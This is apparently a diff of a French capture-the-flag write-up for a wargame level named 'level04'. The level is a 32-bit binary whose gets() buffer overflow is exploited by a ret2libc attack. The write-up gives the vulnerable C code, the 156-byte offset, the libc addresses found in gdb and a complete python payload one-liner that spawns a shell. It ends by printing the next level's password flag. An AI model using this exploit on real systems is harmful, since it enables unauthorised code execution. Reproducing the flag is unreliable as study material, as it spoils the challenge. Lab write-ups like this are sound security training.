@@ -1,71 +1,124 @@
+# Level04 - Buffer Overflow + ret2libc
 
-env - gdb ./level04 -ex "unset env LINES" -ex "unset env COLUMNS" -ex "set follow-fork-mode child"
-env -i PWD=$PWD /home/users/level04/level04
+## Code vulnérable
 
-DANS GDB:
+```c
+int main(void) {
+    char shellcode_buf[128];
+    pid_t child_pid;
 
-set follow-fork-mode child
+    child_pid = fork();
 
-
-
-
-On va creer notre payload en assembleur.
-Avec des instructions propre afin de pouvoir cat le fichier pass.
-Et on rajoutera les nospleds et le payload a la fin !
-
-
-Pour compiler notre assembleur
+    if (child_pid == 0) {
+        // Child: trace + read input
+        prctl(PR_SET_PDEATHSIG, 1);
+        ptrace(PTRACE_TRACEME, 0, 0, 0);
+        puts("Give me some shellcode, k");
+        gets(shellcode_buf);  // ⚠️ BUFFER OVERFLOW
+    } else {
+        // Parent: kill child on execve (syscall 11)
+        do {
+            wait(&wait_status);
+            syscall_number = ptrace(PTRACE_PEEKUSER, child_pid, 0x2c, 0);
+        } while (syscall_number != 11);
+        
+        kill(child_pid, SIGKILL);  // Block execve!
+    }
+    return 0;
+}
 ```
-gcc -m32 -nostdlib /tmp/script.s -o /tmp/payload.o
-objcopy -O binary --only-section=.text /tmp/payload.o /tmp/payload.bin
+
+**Vulnérabilité** : `gets()` sans bounds → buffer overflow.  
+**Piège** : Parent tue le child si syscall 11 (execve) est appelé → shellcode classique ne marche pas.
+
+---
+
+## Stratégie : Ret2libc
+
+Plutôt que d'exécuter du shellcode, on appelle `system("/bin/sh")` via la libc.
+
+**Payload** :
+```
+[buffer overflow] + [return address = system()] + [exit()] + ["/bin/sh" pointer]
 ```
 
+---
 
-En theorie ce serait ca 
+## Étape 1 : Trouver l'offset
 
-```
-(cat /tmp/payload.bin; cat) | env -i PWD=$PWD /home/users/level04/level04
-```
+Utiliser **cyclic pattern** (Image 2) :
+- Pattern : `AaA0Aa1Aa2Aa3A...` (200 bytes)
+- Register qui crash : `0x41326641`
+- Offset trouvé : **156 bytes**
 
+![alt text](image.png)
 
+---
 
-## Fuck this shit were doing a RETtoLibc
+## Étape 2 : Énumérer les addresses
 
-We need system, bin sh, and exit for fun.
+Dans GDB :
 
+```bash
+env -i PWD=$PWD gdb /home/users/level04/level04
+(gdb) set follow-fork-mode child
+(gdb) break main
+(gdb) run
 (gdb) info function system
 0xf7e6aed0  system
 
 (gdb) info function exit
 0xf7e5eb70  exit
 
-info proc mapping
-
-Mapped address spaces:
-
-	Start Addr   End Addr       Size     Offset objfile
-	 0x8048000  0x8049000     0x1000        0x0 /home/users/level04/level04
-	 0x8049000  0x804a000     0x1000        0x0 /home/users/level04/level04
-	 0x804a000  0x804b000     0x1000     0x1000 /home/users/level04/level04
-	0xf7e2b000 0xf7e2c000     0x1000        0x0 
-	0xf7e2c000 0xf7fcc000   0x1a0000        0x0 /lib32/libc-2.15.so
-	0xf7fcc000 0xf7fcd000     0x1000   0x1a0000 /lib32/libc-2.15.so
-	0xf7fcd000 0xf7fcf000     0x2000   0x1a0000 /lib32/libc-2.15.so
-	0xf7fcf000 0xf7fd0000     0x1000   0x1a2000 /lib32/libc-2.15.so
-
-
-find 0xf7e2c000, 0xf7fcc000, "/bin/sh"
+(gdb) find 0xf7e2c000, 0xf7fcc000, "/bin/sh"
 0xf7f897ec
+```
 
-UNE RET TO LIB ATTAQUE CA EXECUTE SYSTEM()
-LES DEUX ADDRESSES APRES CEST LES ARGUMENTS DU COUP
-YOUPI
+**Addresses trouvées** :
+- `system()` : `0xf7e6aed0`
+- `exit()` : `0xf7e5eb70`
+- `"/bin/sh"` : `0xf7f897ec`
+
+---
+
+## Étape 3 : Construire le payload
+
+Stack ROP (little-endian x86) :
 
 ```
+[156 x 'A'] + [system] + [exit] + [/bin/sh]
+```
+
+En hex (little-endian) :
+```
+A * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"
+```
+
+Logique :
+1. Overflow 156 bytes → overwrite RIP
+2. RIP = `system()` → exécute system
+3. Arg1 (via stack) = `"/bin/sh"` pointer
+4. `exit()` en return pour quitter proprement
+
+---
+
+## Étape 4 : Exploitation
+
+```bash
+env -i PWD=$PWD /home/users/level04/level04 << EOF
+$(python -c 'print "A" * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"')
+EOF
+```
+
+Ou en one-liner :
+
+```bash
 (python -c 'print "A" * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"'; cat) | ./level04
+```
 
+Shell obtenu → cat flag :
+
+```bash
 cat /home/users/level05/.pass
-
-FLAG:
-`3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN`
-
+# 3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN
+```
